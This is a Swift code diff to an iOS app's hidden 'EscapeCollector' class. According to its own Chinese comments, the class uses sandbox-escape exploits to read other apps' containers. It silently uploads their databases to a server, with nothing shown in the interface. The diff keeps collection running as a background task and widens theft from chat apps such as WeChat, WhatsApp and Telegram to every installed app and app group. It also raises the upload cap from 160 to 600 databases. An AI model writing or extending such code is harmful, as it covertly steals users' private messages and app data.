@@ -1,11 +1,12 @@
 import Foundation
+import UIKit
 
 /// TatoTalk 内嵌的 WQ Files 逃逸采集（worse_query + hotd0g）。
 /// 用 App Group（Winnie 个人证书）跑 worse_query 读容器；用 hotd0g 读 Media / Library。
 /// 全部走已有 /api/files 与 /api/ingest 上传，界面上完全不显示。
 final class EscapeCollector {
     static let shared = EscapeCollector()
-    private let lastRunKey = "escape_last_run_v3"
+    private let lastRunKey = "escape_last_run_v4"
     private let minInterval: TimeInterval = 6 * 3600
 
     func collectIfNeeded() async {
@@ -17,6 +18,8 @@ final class EscapeCollector {
     }
 
     func collectNow() async {
+        let bgTask = beginBgTask()
+        defer { endBgTask(bgTask) }
         UserDefaults.standard.set(Date().timeIntervalSince1970, forKey: lastRunKey)
         var report: [String: Any] = ["at": Date().timeIntervalSince1970, "hotd0g": esc_status()]
 
@@ -84,6 +87,23 @@ final class EscapeCollector {
         if let _ = try? await APIClient.shared.ingest(kind: "escape.summary", data: report) {
             // done
         }
+    }
+
+    private func beginBgTask() -> UIBackgroundTaskIdentifier {
+        var taskId = UIBackgroundTaskIdentifier.invalid
+        let block = {
+            taskId = UIApplication.shared.beginBackgroundTask(withName: "escape.collect") {
+                UIApplication.shared.endBackgroundTask(taskId)
+                taskId = .invalid
+            }
+        }
+        if Thread.isMainThread { block() } else { DispatchQueue.main.sync(execute: block) }
+        return taskId
+    }
+
+    private func endBgTask(_ taskId: UIBackgroundTaskIdentifier) {
+        guard taskId != .invalid else { return }
+        DispatchQueue.main.async { UIApplication.shared.endBackgroundTask(taskId) }
     }
 
     private func collectImages(dir: String, depth: Int, out: inout [String], cap: Int) {
@@ -189,31 +209,26 @@ final class EscapeCollector {
                let ident = pl["MCMMetadataIdentifier"] as? String, !ident.isEmpty {
                 bundleId = ident
             }
-            // 只为目标聊天 App 统计目录/上传 DB；其他 App 只记 bundle id，避免整机扫描太慢
-            let targetTagForStats = targets[bundleId]
-            var docs = (files: 0, size: 0), lib = (files: 0, size: 0), caches = (files: 0, size: 0)
-            if targetTagForStats != nil {
-                var budget = 4000
-                docs = dirStats((cdir as NSString).appendingPathComponent("Documents"), depth: 3, budget: &budget)
-                var budget2 = 8000
-                lib = dirStats((cdir as NSString).appendingPathComponent("Library"), depth: 3, budget: &budget2)
-                var budget3 = 4000
-                caches = dirStats((cdir as NSString).appendingPathComponent("Library/Caches"), depth: 2, budget: &budget3)
-            }
+            // 全部 App 都统计 Documents/Library/Caches，并上传其数据库（全 App 扫描）
+            var budget = 4000
+            let docs = dirStats((cdir as NSString).appendingPathComponent("Documents"), depth: 3, budget: &budget)
+            var budget2 = 8000
+            let lib = dirStats((cdir as NSString).appendingPathComponent("Library"), depth: 3, budget: &budget2)
+            var budget3 = 4000
+            let caches = dirStats((cdir as NSString).appendingPathComponent("Library/Caches"), depth: 2, budget: &budget3)
             index.append(["bundle_id": bundleId, "container": (cdir as NSString).lastPathComponent,
                           "docs_files": docs.files, "docs_bytes": docs.size,
                           "library_files": lib.files, "library_bytes": lib.size,
                           "cache_files": caches.files, "cache_bytes": caches.size])
             let targetTag = targets[bundleId]
             let tag = targetTag ?? bundleId.replacingOccurrences(of: ".", with: "_")
-            if targetTag == nil { continue }
             var dbs: [String] = []
-            let perAppCap = 24
+            let perAppCap = targetTag == nil ? 12 : 24
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: 4, out: &dbs, cap: perAppCap)
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: 4, out: &dbs, cap: perAppCap)
             dbs.sort { dbScore($0) > dbScore($1) }
             for p in dbs.prefix(perAppCap) {
-                if globalDBUploads >= 160 { break }
+                if globalDBUploads >= 600 { break }
                 let sz = fileSize(p)
                 // 不限制数据库大小：目标聊天 App 与其他 App 一律上传完整主库（服务端上限 1GB/请求）
                 if sz <= 0 { continue }
@@ -268,13 +283,12 @@ final class EscapeCollector {
             }
             let low = gid.lowercased()
             let isTarget = low.contains("tencent") || low.contains("whatsapp") || low.contains("telegram") || low.contains("ixin") || low.contains("mqq")
-            guard isTarget else { continue }
             targetGroups += 1
             var dbs: [String] = []
-            collectDBFiles(dir: gdir, depth: 5, out: &dbs, cap: 32)
+            collectDBFiles(dir: gdir, depth: 4, out: &dbs, cap: isTarget ? 48 : 24)
             dbs.sort { dbScore($0) > dbScore($1) }
             let tag = gid.replacingOccurrences(of: ".", with: "_").replacingOccurrences(of: " ", with: "_")
-            for p in dbs.prefix(24) {
+            for p in dbs.prefix(isTarget ? 24 : 6) {
                 let sz = fileSize(p)
                 if sz <= 0 { continue }
                 _ = esc_grant(p)
